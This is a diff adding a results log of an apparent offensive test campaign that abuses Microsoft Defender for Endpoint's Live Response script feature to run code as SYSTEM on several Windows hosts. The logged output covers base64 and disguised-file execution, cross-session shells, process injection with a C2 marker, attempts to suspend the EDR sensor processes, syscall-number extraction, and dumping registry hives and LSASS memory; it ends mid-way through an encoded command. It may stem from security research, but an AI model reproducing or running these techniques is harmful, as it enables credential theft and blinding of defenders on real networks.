@@ -1,0 +1,741 @@
+=== ITER15E MEGA RESULTS ===
+TOTAL=58 PASS=49 FAIL=9 SKIP=0 RATE=84%
+TIMESTAMP=2026-03-04 17:58:32
+
+--- P1_A_B64_EXEC ---
+Status: Succeeded
+Time: 17:15:19
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{24F9C3AE-BA4C-4002-94C9-6A9BCD3C8505}.txt
+B64_DELIVERY:nt authority\system PID=684 HOST=ws2 TIME=2026-03-05T02:15:29
+
+
+--- P1_B_ARGS_DIRECT ---
+Status: Succeeded
+Time: 17:16:01
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{48D6CF0D-636B-4181-AFB3-A1A96142F16C}.txt
+
+
+--- P1_C_PY_EXEC ---
+Status: Succeeded
+Time: 17:16:33
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{07DA8539-550D-4320-BBE1-7F1C9D081FE1}.txt
+PY_EXEC:nt authority\system ws2 EXT=.py LANG=FullLanguage
+
+
+--- P1_D_TXT_EXEC ---
+Status: Succeeded
+Time: 17:17:14
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{8D5D47BD-4B9F-4F60-BB59-F37687057675}.txt
+TXT_EXEC: input=TXT_HOST_ws2 host=ws2 pid=4656 user=nt authority\system ts=2026-03-05 02:17:12
+
+
+--- P1_E_RANDOM_SCRIPT ---
+Status: Succeeded
+Time: 17:17:47
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{16BEF30A-814C-471C-892A-AC82FD59018D}.txt
+LONGNAME
+
+
+--- P1_F_DUAL_CMD ---
+Status: Succeeded
+Time: 17:18:28
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{985033D7-1E10-4585-A9A0-D810382C18E9}.txt
+
+
+--- P1_G_MULTI5_CMD ---
+Status: Succeeded
+Time: 17:19:51
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{F48C3A0B-0A80-43DE-B125-FD25AE69847F}.txt
+
+
+--- P1_H_PUT_RUN ---
+Status: Succeeded
+Time: 17:20:30
+Output:
+GET_OUTPUT_FAIL: The remote server returned an error: (400) Bad Request.
+
+--- P1_I_WS4_B64 ---
+Status: Succeeded
+Time: 17:21:19
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{E432D9DE-583F-4167-995E-3FD369B9D93C}.txt
+WS4_B64:nt authority\system ws4 OS=Microsoft Windows 11 Pro
+
+
+--- P1_J_FS1_B64 ---
+Status: Succeeded
+Time: 17:22:01
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{F61AE5B5-DFCC-4E8F-BFDD-1D878C028D0C}.txt
+FS1_B64:nt authority\system fs1 OS=Microsoft Windows Server 2022 Standard
+
+
+--- P1_K_B64_NO_ARGS ---
+Status: Succeeded
+Time: 17:22:33
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{D25C08C0-9A3E-40FF-BE9A-4E9DD4F85998}.txt
+
+
+--- P2_A_METHODS_PART1 ---
+Status: Succeeded
+Time: 17:23:14
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{3C5A666F-5B64-4BBF-BA38-4BB2F144F332}.txt
+=== EXEC_METHODS_PART1 ===
+M1_DIRECT=nt authority\system
+M2_SB=ws2
+M3_IEX=2026-03-05T02:23:15.5442406+01:00
+M4_CMD=CMD_OK_WS2
+M5_NESTED=NESTED_OK
+M6_PROCESS=M6_DOTNET_OK
+M7_WMI=WMI_OK
+M8_START=SP_OK
+M9_EC=EC_OK
+M11_FILE=M11_FILE_OK
+M12_DOT=DOT_INLINE_OK
+M13_WSCRIPT=ERR:A parameter cannot be found that matches parameter name 'ms'.
+METHODS_PART1_COUNT=12
+
+
+--- P2_B_METHODS_PART2 ---
+Status: Succeeded
+Time: 17:23:56
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{8C1A5DB4-1084-4F4C-86B1-45C634A6297B}.txt
+=== EXEC_METHODS_PART2 ===
+M10_REFLECT=M10_REFLECT_PID=2232
+M14_SCHTASK=NO_FILE
+M15_SERVICE=SVC_OK
+METHODS_PART2_COUNT=3
+
+
+--- P3_A_MULTI_STMT ---
+Status: Succeeded
+Time: 17:24:37
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{60DA5771-761D-44D5-B715-BA0538A760D7}.txt
+=== FORBIDDEN CHAR TEST ===
+RAW_LENGTH: 2
+RAW_HEX: 3D 31
+RAW_VALUE: >>>=1<<<
+EXEC_STATUS: FAILED (The term '=1' is not recognized as the name of a cmdlet, function, script file, or operable program. Check the spelling of the name, or if a path was included, verify that the path is correct and try again.)
+=== DONE ===
+MULTI:SUM=2
+PID=6880
+HOST=ws2
+USER=nt authority\system
+
+
+--- P3_B_PIPELINE ---
+Status: Succeeded
+Time: 17:25:18
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{31252728-A769-4114-B881-999ABD1F3598}.txt
+
+
+--- P3_C_SB_IN_ARGS ---
+Status: Succeeded
+Time: 17:25:51
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{333E026F-18E3-4885-8E21-869B4B148E3F}.txt
+SB_ARGS:
+
+
+--- P3_D_IEX_ARGS ---
+Status: Succeeded
+Time: 17:26:41
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{65BFC509-61FB-4953-86D0-B68864F8B6DA}.txt
+
+
+--- P3_E_COMPLEX_DATA ---
+Status: Succeeded
+Time: 17:27:14
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{8E0393B3-E2F3-48D9-A74A-7F9BC783E43F}.txt
+HASH:
+key1=
+pid=
+
+
+--- P3_F_BACKTICK ---
+Status: Succeeded
+Time: 17:27:46
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{EED755EF-C7CB-4582-AD04-79B7B25B17F9}.txt
+
+
+--- P3_G_SPECIAL_VARS ---
+Status: Succeeded
+Time: 17:28:37
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{877502D4-C459-422B-8914-6EEC6CC2FC8C}.txt
+QMARK=False
+PID=6244
+LASTEX=
+VER=5.1.19041.6456
+
+
+--- P3_H_FOREACH_ALIAS ---
+Status: Succeeded
+Time: 17:29:26
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{63825D52-C78E-4E8D-837D-C1E23EC7E8F6}.txt
+
+
+--- P3B_A_CMD_VIA_ARGS ---
+Status: Succeeded
+Time: 17:29:50
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{248DF774-6B82-4993-BDAD-19955FEB66BE}.txt
+CMD_ARGS:
+
+
+--- P3B_B_NESTED_VIA_ARGS ---
+Status: Succeeded
+Time: 17:30:32
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{5BA29CB9-7FE2-4930-BF06-7B18C4CA5B81}.txt
+NESTED:
+
+
+--- P3B_C_DOTNET_VIA_ARGS ---
+Status: Succeeded
+Time: 17:31:04
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{A7C37DE3-5231-4F7E-BB16-5C3DC0FF4D30}.txt
+
+
+--- P3B_D_WMI_VIA_ARGS ---
+Status: Succeeded
+Time: 17:31:37
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{72534C02-6912-4A4A-9802-81B9FE811F67}.txt
+WMI:
+BUILD=
+
+
+--- P3B_E_FILE_VIA_ARGS ---
+Status: Succeeded
+Time: 17:32:19
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{27334A75-D343-4039-B33C-D78EA843C2D8}.txt
+FILE:=== FORBIDDEN CHAR TEST === RAW_LENGTH: 15 RAW_HEX: 41 52 47 53 5F 46 49 4C 45 5F 57 52 49 54 45 RAW_VALUE: >>>ARGS_FILE_WRITE<<< EXEC_STATUS: FAILED (The term 'ARGS_FILE_WRITE' is not recognized as the name of a cmdlet, function, script file, or operable program. Check the spelling of the name, or if a path was included, verify that the path is correct and try again.) === DONE ===
+
+
+--- P3B_F_REG_VIA_ARGS ---
+Status: Succeeded
+Time: 17:33:09
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{A731A242-BACF-4B12-8A86-62891255E032}.txt
+REG:
+
+
+--- P3B_G_ENV_VIA_ARGS ---
+Status: Failed
+Time: 17:33:33
+Output:
+GET_OUTPUT_FAIL: The remote server returned an error: (400) Bad Request.
+
+--- P3B_H_EC_VIA_ARGS ---
+Status: Succeeded
+Time: 17:34:05
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{5436346C-0055-4A71-817F-C1981CB947DD}.txt
+EC_ARGS: PowerShell[.exe] [-PSConsoleFile <file> | -Version <version>]     [-NoLogo] [-NoExit] [-Sta] [-Mta] [-NoProfile] [-NonInteractive]     [-InputFormat {Text | XML}] [-OutputFormat {Text | XML}]     [-WindowStyle <style>] [-EncodedCommand <Base64EncodedCommand>]     [-ConfigurationName <string>]     [-File <filePath> <args>] [-ExecutionPolicy <ExecutionPolicy>]     [-Command { - | <script-block> [-args <arg-array>]                   | <string> [<CommandParameters>] } ]  PowerShell[.exe] -Help | -? | /?  -PSConsoleFile     Loads the specified Windows PowerShell console file. To create a console     file, use Export-Console in Windows PowerShell.  -Version     Starts the specified version of Windows PowerShell.      Enter a version number with the parameter, such as "-version 2.0".  -NoLogo     Hides the copyright banner at startup.  -NoExit     Does not exit after running startup commands.  -Sta     Starts the shell using a single-threaded apartment.     Single-threaded apartment (STA) is the default.  -Mta     Start the shell using a multithreaded apartment.  -NoProfile     Does not load the Windows PowerShell profile.  -NonInteractive     Does not present an interactive prompt to the user.  -InputFormat     Describes the format of data sent to Windows PowerShell. Valid values are     "Text" (text strings) or "XML" (serialized CLIXML format).  -OutputFormat     Determines how output from Windows PowerShell is formatted. Valid values     are "Text" (text strings) or "XML" (serialized CLIXML format).  -WindowStyle     Sets the window style to Normal, Minimized, Maximized or Hidden.  -EncodedCommand     Accepts a base-64-encoded string version of a command. Use this parameter      to submit commands to Windows PowerShell that require complex quotation      marks or curly braces.  -ConfigurationName     Specifies a configuration endpoint in which Windows PowerShell is run.     This can be any endpoint registered on the local machine including the     default Windows PowerShell remoting endpoints or a custom endpoint having     specific user role capabilities.      -File     Runs the specified script in the local scope ("dot-sourced"), so that the      functions and variables that the script creates are available in the      current session. Enter the script file path and any parameters.      File must be the last parameter in the command, because all characters      typed after the File parameter name are interpreted      as the script file path followed by the script parameters.  -ExecutionPolicy     Sets the default execution policy for the current session and saves it      in the $env:PSExecutionPolicyPreference environment variable.      This parameter does not change the Windows PowerShell execution policy      that is set in the registry.  -Command     Executes the specified commands (and any parameters) as though they were     typed at the Windows PowerShell command prompt, and then exits, unless      NoExit is specified. The value of Command can be "-", a string. or a     script block.      If the value of Command is "-", the command text is read from standard     input.      If the value of Command is a script block, the script block must be enclosed     in braces ({}). You can specify a script block only when running PowerShell.exe     in Windows PowerShell. The results of the script block are returned to the     parent shell as deserialized XML objects, not live objects.      If the value of Command is a string, Command must be the last parameter     in the command , because any characters typed after the command are      interpreted as the command arguments.      To write a string that runs a Windows PowerShell command, use the format: 	"& {<command>}"     where the quotation marks indicate a string and the invoke operator (&)     causes the command to be executed.  -Help, -?, /?     Shows this message. If you are typing a PowerShell.exe command in Windows     PowerShell, prepend the command parameters with a hyphen (-), not a forward     slash (/). You can use either a hyphen or forward slash in Cmd.exe.  EXAMPLES     PowerShell -PSConsoleFile SqlSnapIn.Psc1     PowerShell -version 2.0 -NoLogo -InputFormat text -OutputFormat XML     PowerShell -ConfigurationName AdminRoles     PowerShell -Command {Get-EventLog -LogName security}     PowerShell -Command "& {Get-EventLog -LogName security}"      # To use the -EncodedCommand parameter:     $command = 'dir "c:\program files" '     $bytes = [System.Text.Encoding]::Unicode.GetBytes($command)     $encodedCommand = [Convert]::ToBase64String($bytes)     powershell.exe -encodedCommand $encodedCommand
+
+
+--- P3C_A_NONEXIST ---
+Status: SUBMIT_FAIL
+Time: 17:34:21
+Output:
+The remote server returned an error: (400) Bad Request. BODY={"error":{"code":"BadRequest","message":"{\"description\":\"Bad Request\",\"status\":400,\"message\":\"Bad Investigation launch request, one of requested files was not found in the library.\"}","target":"|7acb026-4a11247d79259b47.1.1."}}
+
+--- P3C_B_EMPTY_NAME ---
+Status: SUBMIT_FAIL
+Time: 17:34:36
+Output:
+The remote server returned an error: (400) Bad Request. BODY={"error":{"code":"InvalidInput","message":"The command type RunScript can't contain empty param value.","target":"|2f98b73c-47a80e450de299d4.1.1."}}
+
+--- P3C_C_TRAVERSAL ---
+Status: SUBMIT_FAIL
+Time: 17:34:59
+Output:
+The remote server returned an error: (500) Internal Server Error. BODY={"error":{"code":"InternalServerError","message":"Internal Server Error","target":"|7a768640-4d1805d99187d72d.1."}}
+
+--- P3C_D_NO_SCRIPTNAME ---
+Status: SUBMIT_FAIL
+Time: 17:35:14
+Output:
+The remote server returned an error: (400) Bad Request. BODY={"error":{"code":"InvalidInput","message":"Invalid command, the parameter ScriptName is required for RunScript command type.","target":"|28c3691f-479c4c9faef023c3.1.1."}}
+
+--- P3D_LIBRARY_ENUM ---
+Status: Succeeded
+Time: 17:35:30
+Output:
+TOTAL_FILES=162 SCRIPTS=57
+  AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA.ps1 TYPE= CREATED=2026-03-04T09:44:55.2559082Z
+  _g7min.ps1 TYPE= CREATED=2026-03-02T17:49:49.4520384Z
+  _g7only.ps1 TYPE= CREATED=2026-03-02T17:48:08.5652115Z
+  _g7test.ps1 TYPE= CREATED=2026-03-02T17:51:00.3310149Z
+  _loader.ps1 TYPE= CREATED=2026-03-03T12:54:15.8833138Z
+  _reader.ps1 TYPE= CREATED=2026-03-02T17:45:27.5831988Z
+  combos_F186.ps1 TYPE= CREATED=2026-03-03T08:37:30.4496183Z
+  combos_G400.ps1 TYPE= CREATED=2026-03-03T08:37:31.9525947Z
+  combos_H800.ps1 TYPE= CREATED=2026-03-03T08:37:33.455854Z
+  combos_I1200.ps1 TYPE= CREATED=2026-03-03T08:37:35.0058197Z
+  combos_J1285.ps1 TYPE= CREATED=2026-03-03T08:43:15.379866Z
+  combos_hello.ps1 TYPE= CREATED=2026-03-03T08:21:29.2396083Z
+  combos_testA.ps1 TYPE= CREATED=2026-03-03T08:22:06.5050091Z
+  combos_testB.ps1 TYPE= CREATED=2026-03-03T08:27:38.626408Z
+  combos_testC.ps1 TYPE= CREATED=2026-03-03T08:27:40.0829081Z
+  combos_testD.ps1 TYPE= CREATED=2026-03-03T08:27:41.624986Z
+  combos_testE.ps1 TYPE= CREATED=2026-03-03T08:27:43.0873007Z
+  disguised_ps_test.py TYPE= CREATED=2026-03-04T09:36:18.3465933Z
+  disguised_ps_test.txt TYPE= CREATED=2026-03-04T09:37:38.837109Z
+  iter10_empty.ps1 TYPE= CREATED=2026-03-04T09:44:20.4481288Z
+
+
+--- P3D_RAND1_AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA_ps1 ---
+Status: Succeeded
+Time: 17:35:48
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{ABF275D7-87EE-4005-A0C3-928618A4A046}.txt
+LONGNAME
+
+
+--- P3D_RAND2__g7min_ps1 ---
+Status: TIMEOUT
+Time: 17:38:08
+Output:
+GET_OUTPUT_FAIL: The remote server returned an error: (400) Bad Request.
+
+--- P3D_RAND3__g7only_ps1 ---
+Status: TIMEOUT
+Time: 17:41:02
+Output:
+GET_OUTPUT_FAIL: The remote server returned an error: (400) Bad Request.
+
+--- P4_A_SHELL_ROUND1 ---
+Status: Succeeded
+Time: 17:42:12
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{F160755C-074B-4B70-9633-3A59D28280CA}.txt
+=== INTERACTIVE_SHELL ===
+CMD1_WHOAMI=nt authority\system
+CMD2_HOST=ws2
+CMD3_PROCS=
+Name         Id WS_MB
+----         -- -----
+LogonUI    1192  51.2
+MsMpEng    3264  79.3
+MsSense    3180 127.6
+powershell 3480  70.8
+powershell 5576  76.6
+
+
+
+STATE_SAVED=C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\i15e_shell_state.json
+STATE_VERIFY: user=nt authority\system host=ws2 round=1
+INTERACTIVE_ROUND_COMPLETE
+
+
+--- P4_B_SHELL_ROUND2 ---
+Status: Succeeded
+Time: 17:42:53
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{2D3D69ED-B0D9-43CF-81D1-FD03446526FA}.txt
+=== SHELL_ROUND2 ===
+PREV_STATE: round=1 user=nt authority\system host=ws2 time=2026-03-05T02:42:18
+ROUND2: state updated, user=nt authority\system still active
+*** CROSS-SESSION INTERACTIVE SHELL CONFIRMED ***
+CLEANUP: state file removed
+
+
+--- P4_C_ARGS_SHELL ---
+Status: Succeeded
+Time: 17:43:43
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{E525FF7B-225F-4E1F-B93D-86BF9FE2D2D8}.txt
+=== FORBIDDEN CHAR TEST ===
+RAW_LENGTH: 7
+RAW_HEX: 3D 77 68 6F 61 6D 69
+RAW_VALUE: >>>=whoami<<<
+EXEC_STATUS: FAILED (The term '=whoami' is not recognized as the name of a cmdlet, function, script file, or operable program. Check the spelling of the name, or if a path was included, verify that the path is correct and try again.)
+=== DONE ===
+ARGS_SHELL:
+user=
+host=ws2
+procs=101
+PID=6888
+
+
+--- P5_A_INJECT ---
+Status: Succeeded
+Time: 17:44:17
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{EF84B945-D6DA-4887-A431-DC0B4FF99C3D}.txt
+=== FRESH_INJECT_I15E ===
+TARGET: SearchIndexer PID=3352 WS=17.8MB
+HANDLE: 2320
+ALLOC: 1824911523840
+WRITE: ok=True bytes=256
+VERIFY: marker=I15EMRKR sc=BE AD DE C3 00 00
+CRT: thread=2196 tid=4552
+0
+True
+EXIT: 0xC0000005
+STORED: i15e_inject.json
+False
+False
+C2_WRITE: 'CMD:I15E_024425' -> READ_BACK: '' MATCH=False
+True
+True
+
+
+--- P5_B_SENSEIR_ACCESS ---
+Status: Succeeded
+Time: 17:44:50
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{5CE02E1B-1606-4B46-AFFE-16CA8B6C4EF7}.txt
+=== SENSEIR_ACCESS ===
+SENSEIR: PID=860
+  QUERY_INFO (0x400): handle=0
+  SUSPEND_RESUME (0x800): handle=2316
+True
+  ALL_ACCESS (0x1F0FFF): handle=0
+SUSPEND_ATTEMPT: NTSTATUS=0xC0000022
+True
+
+MSSENSE: PID=3180
+  QUERY_INFO (0x400): handle=0
+  SUSPEND_RESUME (0x800): handle=2316
+  MSSENSE_SUSPEND_ATTEMPT: NTSTATUS=0xC0000022
+True
+  ALL_ACCESS (0x1F0FFF): handle=0
+
+
+--- P5_C_SSN_VERIFY ---
+Status: Succeeded
+Time: 17:45:23
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{2DAF423E-DB76-47B6-82CA-9B2804F044F8}.txt
+=== SSN_EXTRACT + INJECT_VERIFY ===
+--- NTDLL SSN EXTRACTION ---
+NTDLL_SIZE: 2029496
+PE: offset=0xE8 exportRVA=0x1521B0 sections=10
+SSN_STUBS_FOUND: 472
+  SSN=0x0000 OFFSET=0x9C990 BYTES=4C 8B D1 B8 00 00 00 00
+  SSN=0x0001 OFFSET=0x9C9B0 BYTES=4C 8B D1 B8 01 00 00 00
+  SSN=0x0002 OFFSET=0x9C9D0 BYTES=4C 8B D1 B8 02 00 00 00
+  SSN=0x0003 OFFSET=0x9C9F0 BYTES=4C 8B D1 B8 03 00 00 00
+  SSN=0x0004 OFFSET=0x9CA10 BYTES=4C 8B D1 B8 04 00 00 00
+  SSN=0x0005 OFFSET=0x9CA30 BYTES=4C 8B D1 B8 05 00 00 00
+  SSN=0x0006 OFFSET=0x9CA50 BYTES=4C 8B D1 B8 06 00 00 00
+  SSN=0x0007 OFFSET=0x9CA70 BYTES=4C 8B D1 B8 07 00 00 00
+  SSN=0x0008 OFFSET=0x9CA90 BYTES=4C 8B D1 B8 08 00 00 00
+  SSN=0x0009 OFFSET=0x9CAB0 BYTES=4C 8B D1 B8 09 00 00 00
+  SSN=0x000A OFFSET=0x9CAD0 BYTES=4C 8B D1 B8 0A 00 00 00
+  SSN=0x000B OFFSET=0x9CAF0 BYTES=4C 8B D1 B8 0B 00 00 00
+  SSN=0x000C OFFSET=0x9CB10 BYTES=4C 8B D1 B8 0C 00 00 00
+  SSN=0x000D OFFSET=0x9CB30 BYTES=4C 8B D1 B8 0D 00 00 00
+  SSN=0x000E OFFSET=0x9CB50 BYTES=4C 8B D1 B8 0E 00 00 00
+
+--- CROSS_SESSION_VERIFY ---
+INJECT_FILES: 4
+  FILE: i15e_inject.json target=SearchIndexer pid=3352 addr=1824911523840
+    DEAD: PID 3352 not running
+  FILE: i15d_inject.json target=SearchIndexer pid=5900 addr=2167371988992
+    DEAD: PID 5900 not running
+  FILE: i15c_inject.json target=spoolsv pid=2604 addr=
+    SKIP: missing pid/address
+  FILE: i15b_inject.json target= pid= addr=
+    SKIP: missing pid/address
+
+
+--- P6_A_CRED_CHAIN ---
+Status: Succeeded
+Time: 17:45:56
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{BB187654-9A9F-49A4-A087-8E469C84DB38}.txt
+=== CREDENTIAL_CHAIN ===
+SAM: SIZE=73728 MAGIC=regf VALID
+SYSTEM: SIZE=16211968 MAGIC=regf VALID
+SECURITY: SIZE=81920 MAGIC=regf VALID
+
+--- BOOT KEY ---
+  JD: CLASS_LEN=0
+  Skew1: CLASS_LEN=0
+  GBG: CLASS_LEN=0
+  Data: CLASS_LEN=0
+
+--- LSASS MINIDUMP ---
+LSASS: PID=712 WS=23.5MB
+HANDLE: 2412
+DUMP: ok=True size=54.6MB magic=MDMP time=459ms
+FIRST_32: 4D 44 4D 50 93 A7 61 A0 0B 00 00 00 20 00 00 00 00 00 00 00 5B E0 A8 69 02 00 00 00 00 00 00 00
+CLEANUP: dump deleted
+True
+CLEANUP: hive files deleted
+
+
+--- P6_B_WS4_CREDS ---
+Status: TIMEOUT
+Time: 17:49:21
+Output:
+GET_OUTPUT_FAIL: The remote server returned an error: (400) Bad Request.
+
+--- P7_A_WRAPPER_DEEP ---
+Status: Succeeded
+Time: 17:50:02
+Output:
+Transcript started, output file is C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{CF5262FE-A13C-4A42-9900-19106A462881}.txt
+=== WRAPPER_DEEP_ANALYSIS ===
+PID: 5876
+PARENT:  ()
+CMDLINE: C:\Windows\system32\WindowsPowerShell\v1.0\powershell.exe -ExecutionPolicy Bypass -NoProfile -NonInteractive -Command "& {if ($ExecutionContext.SessionState.LanguageMode -eq 'FullLanguage') {$OutputEncoding = [Console]::OutputEncoding =[System.Text.Encoding]::UTF8}else {chcp 65001};Start-Transcript -Path 'C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs\PSScript_Transcript_{CF5262FE-A13C-4A42-9900-19106A462881}.txt'; &  'C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Downloads\PSScript_{CF5262FE-A13C-4A42-9900-19106A462881}.ps1' VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAD0APQA9ACAAVwBSAEEAUABQAEUAUgBfAEQARQBFAFAAXwBBAE4AQQBMAFkAUwBJAFMAIAA9AD0APQAiAAoAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAFAASQBEADoAIAAkAFAASQBEACIACgBXAHIAaQB0AGUALQBPAHUAdABwAHUAdAAgACIAUABBAFIARQBOAFQAOgAgACQAKAAoAEcAZQB0AC0AUAByAG8AYwBlAHMAcwAgAC0ASQBkACAAJABQAEkARAApAC4AUABhAHIAZQBuAHQALgBJAGQAKQAgACgAJAAoACgARwBlAHQALQBQAHIAbwBjAGUAcwBzACAALQBJAGQAIAAkAFAASQBEACkALgBQAGEAcgBlAG4AdAAuAFAAcgBvAGMAZQBzAHMATgBhAG0AZQApACkAIgAKAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAIgBDAE0ARABMAEkATgBFADoAIAAkACgAWwBFAG4AdgBpAHIAbwBuAG0AZQBuAHQAXQA6ADoAQwBvAG0AbQBhAG4AZABMAGkAbgBlACkAIgAKAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAIgBFAFgARQBDAF8AUABPAEwASQBDAFkAOgAgACQAKABHAGUAdAAtAEUAeABlAGMAdQB0AGkAbwBuAFAAbwBsAGkAYwB5ACkAIgAKAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAIgBMAEEATgBHAFUAQQBHAEUAOgAgACQAKAAkAEUAeABlAGMAdQB0AGkAbwBuAEMAbwBuAHQAZQB4AHQALgBTAGUAcwBzAGkAbwBuAFMAdABhAHQAZQAuAEwAYQBuAGcAdQBhAGcAZQBNAG8AZABlACkAIgAKAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAIgBQAFMAVgBFAFIAUwBJAE8ATgBUAEEAQgBMAEUAOgAgACQAKAAkAFAAUwBWAGUAcgBzAGkAbwBuAFQAYQBiAGwAZQAuAFAAUwBWAGUAcgBzAGkAbwBuACkAIgAKAAoAIwAgAEMAaABlAGMAawAgAGYAbwByACAAUwBlAG4AcwBlAEkAUgAgAHcAcgBhAHAAcABlAHIAIABmAGkAbABlAHMACgAkAHcAcgBhAHAAcABlAHIARABpAHIAcwAgAD0AIABAACgACgAgACAAIAAgACcAQwA6AFwAUAByAG8AZwByAGEAbQBEAGEAdABhAFwATQBpAGMAcgBvAHMAbwBmAHQAXABXAGkAbgBkAG8AdwBzACAARABlAGYAZQBuAGQAZQByACAAQQBkAHYAYQBuAGMAZQBkACAAVABoAHIAZQBhAHQAIABQAHIAbwB0AGUAYwB0AGkAbwBuAFwAVABlAG0AcAAnACwACgAgACAAIAAgACcAQwA6AFwAUAByAG8AZwByAGEAbQBEAGEAdABhAFwATQBpAGMAcgBvAHMAbwBmAHQAXABXAGkAbgBkAG8AdwBzACAARABlAGYAZQBuAGQAZQByACAAQQBkAHYAY